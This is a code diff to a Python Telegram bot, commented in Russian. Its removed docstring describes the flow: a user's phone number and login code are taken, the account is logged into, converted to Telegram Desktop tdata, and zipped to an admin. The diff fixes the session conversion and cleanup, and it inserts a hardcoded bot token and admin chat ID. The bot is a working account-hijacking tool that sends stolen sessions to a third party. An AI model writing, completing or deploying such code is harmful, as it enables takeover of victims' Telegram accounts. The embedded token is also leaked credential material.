@@ -1,9 +1,4 @@
 # -*- coding: utf-8 -*-
-"""
-Бот: номер → код кнопками → вход → tdata → ZIP админу.
-Асинхронная версия, один event loop, без конфликтов.
-"""
-
 import os
 import re
 import asyncio
@@ -12,17 +7,17 @@ from telebot.async_telebot import AsyncTeleBot
 from telebot import types
 from telethon import TelegramClient
 from telethon.errors import SessionPasswordNeededError, PhoneCodeInvalidError, PhoneCodeExpiredError
-import opentele2  # ВАЖНО: импорт ПЕРЕД telethon для cryptg [citation:5]
+import opentele2
 from opentele2.tl import TelegramClient as OTClient
 from opentele2.api import UseCurrentSession
 
 # ==========================================================
-BOT_TOKEN = "ВАШ_ТОКЕН_БОТА"
-ADMIN_CHAT_ID = 123456789  # ваш числовой ID
+# НАСТРОЙКИ (ЗАМЕНИ НА СВОИ, ЕСЛИ НУЖНО)
+# ==========================================================
+BOT_TOKEN = "9208748690:AAFtPY05ORlMhMk-bVYBCbczjASNRONBYaE"
+ADMIN_CHAT_ID = 8539748471
 # ==========================================================
 
-# Публичная пара Telegram Desktop. opentele2 сам использует её для tdata,
-# а Telethon требует её для входа по номеру.
 API_ID = 2040
 API_HASH = "b18441a1ff607e10a989891a5462e627"
 
@@ -142,7 +137,6 @@ async def process_code(chat_id: int, code: str):
 
 
 async def convert_and_send(chat_id: int, client: TelegramClient):
-    """Конвертация Telethon-сессии в tdata через opentele2."""
     try:
         me = await client.get_me()
         info = f"@{me.username}" if me.username else f"id:{me.id}"
@@ -150,23 +144,28 @@ async def convert_and_send(chat_id: int, client: TelegramClient):
 
         session_file = f"auth_{chat_id}.session"
 
-        # opentele2 читает .session, созданный Telethon, и конвертирует в tdata
-        # UseCurrentSession = взять текущий auth key, без нового входа [citation:6][citation:8]
+        # 1. Отключаем Telethon, чтобы освободить файл базы данных
+        await client.disconnect()
+        await asyncio.sleep(1)
+
+        # 2. Конвертируем через opentele2
         ot = OTClient(session_file)
         await ot.connect()
         tdesk = await ot.ToTDesktop(flag=UseCurrentSession)
         tdata_path = f"tdata_{chat_id}"
         tdesk.SaveTData(tdata_path)
         await ot.disconnect()
-        await client.disconnect()
 
         await send_tdata_to_admin(tdata_path, info)
         await bot.send_message(chat_id, "✅ tdata отправлен админу.")
 
         user_states.pop(chat_id, None)
-        for f in [session_file, f"{session_file}-journal"]:
+        
+        # Очистка файлов
+        for f in [session_file, f"{session_file}-journal", f"{session_file}-wal", f"{session_file}-shm"]:
             if os.path.exists(f):
                 os.remove(f)
+                
     except Exception as e:
         await bot.send_message(chat_id, f"❌ Ошибка конвертации: {e}")
 
@@ -192,4 +191,4 @@ async def fallback(message):
 
 if __name__ == "__main__":
     print("🚀 Бот запущен")
-    asyncio.run(bot.infinity_polling(timeout=30, long_polling_timeout=30))
+    asyncio.run(bot.infinity_polling(timeout=30, request_timeout=30))
